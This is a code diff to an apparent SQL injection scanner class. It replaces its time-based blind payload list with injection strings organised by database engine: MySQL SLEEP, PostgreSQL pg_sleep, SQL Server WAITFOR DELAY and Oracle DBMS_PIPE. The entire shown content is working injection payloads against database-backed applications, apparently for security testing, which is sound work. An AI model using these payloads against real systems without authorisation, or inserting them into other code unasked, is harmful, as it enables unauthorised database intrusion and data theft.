@@ -74,17 +74,17 @@ class SQLiPayloads:
     ]
 
     TIME_BASED_BLIND = [
-       "1' AND SLEEP(5)#",
-        "1' AND SLEEP(5)-- -",
-        "' OR (SELECT SLEEP(5))='",
-        "'; WAITFOR DELAY '0:0:5'--",
-        "1'; WAITFOR DELAY '0:0:5'--",
-        "'; SELECT SLEEP(5)--",
-        "1'; SELECT SLEEP(5)--",
-        "'; BENCHMARK(5000000,MD5('test'))--",
-        "1' OR SLEEP(5)-- -",
-        "'; pg_sleep(5)--",
-        "1'; pg_sleep(5)--",
+        #MySQL / MariaDB 
+        "1' AND SLEEP(5)#",                 
+        "1 AND SLEEP(5)#",                   
+        #PostgreSQL 
+        "1' AND (SELECT 1 FROM pg_sleep(5))-- ", 
+        "1 AND (SELECT 1 FROM pg_sleep(5))-- ",   
+        # Microsoft SQL Server
+        "'; WAITFOR DELAY '0:0:5'-- ",            
+        "1; WAITFOR DELAY '0:0:5'-- ",           
+        #Oracle 
+        "1' AND 1=DBMS_PIPE.RECEIVE_MESSAGE(('a'),5)-- ",
     ]
 
     BOOLEAN_BASED_PAIRS = [
